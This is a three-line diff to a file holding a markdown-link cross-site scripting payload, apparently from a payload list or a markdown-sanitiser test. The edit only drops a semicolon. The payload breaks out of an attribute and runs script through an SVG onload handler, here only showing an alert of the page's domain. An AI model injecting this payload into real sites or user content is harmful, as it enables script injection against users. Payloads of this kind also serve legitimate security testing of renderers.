@@ -1,3 +1,3 @@
 [XSS]("><svg/onload=setTimeout(() => {
-    alert(document.domain);
+    alert(document.domain)
 },5000)>)
